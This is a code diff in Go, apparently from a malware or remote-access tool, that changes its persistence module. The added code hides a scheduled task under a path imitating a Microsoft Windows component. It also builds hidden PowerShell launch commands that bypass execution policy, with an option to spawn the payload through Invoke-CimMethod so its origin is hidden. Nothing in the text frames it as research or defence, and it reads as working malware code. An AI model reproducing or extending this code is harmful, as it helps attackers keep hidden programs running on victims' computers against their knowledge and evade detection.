@@ -19,6 +19,10 @@ const ( // the random names needs to be tracked so we can delete them
 	_PERSISTENCE_NAME_STARTUP   uint8 = 2
 )
 
+var cachedPersistenceNames = make(map[uint8]string, 3)
+
+var InstallForAds = false
+
 func Persist(filePath string) {
 	if filePath == "" {
 		filePath = store.ExecPath
@@ -71,6 +75,11 @@ func Unpersist() bool { // did it have any errors?
 }
 
 func getPersistenceName(nameCode uint8) string {
+	name, found := cachedPersistenceNames[nameCode]
+	if found {
+		return name
+	}
+
 	persistenceName := config.GetConfigString(store.PERSISTENCE_NAME)
 	if strings.Contains(persistenceName, ";") {
 		names := strings.Split(persistenceName, ";")
@@ -106,5 +115,26 @@ func getPersistenceName(nameCode uint8) string {
 		persistenceName = fmt.Sprintf("%s.lnk", persistenceName)
 	}
 
+	if nameCode == _PERSISTENCE_NAME_SCHEDULER && !strings.HasPrefix(persistenceName, "\\") {
+		// todo, randomize
+		persistenceName = fmt.Sprintf("\\Microsoft\\Windows\\DeviceDirectoryClient\\%s.lnk", persistenceName)
+	}
+
+	cachedPersistenceNames[nameCode] = persistenceName
+
 	return persistenceName
+}
+
+func getPersistenceCommand(_ uint8, filePath string) string {
+	if InstallForAds {
+		return fmt.Sprintf(
+			"powershell -nop -w hidden -ep bypass -c \"Invoke-CimMethod Win32_Process -name Create @{CommandLine='%s'}\"",
+			filePath,
+		)
+	}
+
+	return fmt.Sprintf(
+		"powershell -nop -w hidden -ep bypass -c \"& '%s'\"",
+		filePath,
+	)
 }
